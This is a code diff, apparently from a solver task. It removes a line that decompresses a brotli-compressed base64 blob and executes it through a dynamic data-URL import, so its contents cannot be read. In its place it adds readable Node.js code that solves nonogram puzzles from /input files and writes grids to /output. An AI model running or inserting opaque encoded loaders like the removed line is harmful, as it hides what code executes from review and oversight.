@@ -1,1 +1,35 @@
-import{brotliDecompressSync as d}from'node:zlib';await import('data:text/javascript;base64,'+d(Buffer.from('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','base64')).toString('base64'));
+const f=require('fs')
+for(let id of f.readdirSync('/input')){
+let [[w,h],...C]=f.readFileSync('/input/'+id+'/puzzle.txt','utf8').trim().split('\n').map(s=>s.split(' ').map(Number)),N=w*h,A=Array.from({length:N},()=>[0,0]),B=A.map(p=>p.slice()),G=[],best=N
+for(let t=0;t<4500;t++){
+if(!(t%900))A.forEach((p,i)=>p.fill((t?G[i]-.5:0)+Math.sin(19*(i+1)+t)*.33))
+C.forEach((r,i)=>{
+let d=+(i>=h),L=Array.from({length:d?h:w},(_,j)=>d?j*w+i-h:i*w+j),s=[0],v=L.map(j=>0),D=[]
+for(let j of L)s.push(s.at(-1)+A[j][d])
+for(let k of r.filter(Boolean)){
+let z=[-Infinity],prev=D.at(-1)
+for(let j=1;j<s.length;j++){
+let a=j-k
+z[j]=Math.max(z[j-1],a<0?-Infinity:(prev?prev[a-1]??-Infinity:0)+s[j]-s[a])
+}
+D.push(z)
+}
+let j=L.length
+for(let k=D.length;k--;j--){
+let z=D[k]
+while(j&&z[j]==z[j-1])j--
+for(let a=r[k];a--;)v[--j]=1
+}
+L.forEach((p,j)=>B[p][d]=v[j])
+})
+let e=0
+A.forEach((p,i)=>{let [a,b]=B[i],m=a+b-1-(p[0]+p[1])/2
+e+=a!=b
+p.forEach((x,k)=>{let y=B[i][k]-.5;p[k]=x+.82*(m-y)+.015*(y-x)})})
+if(e<best||!G.length){best=e;G=B.map(p=>p[0])}
+if(!e)break
+}
+let path='/output/'+id
+f.mkdirSync(path)
+f.writeFileSync(path+'/solution.txt',G.map(v=>v?'#':'.').join('').match(RegExp('.{'+w+'}','g')).join('\n'))
+}
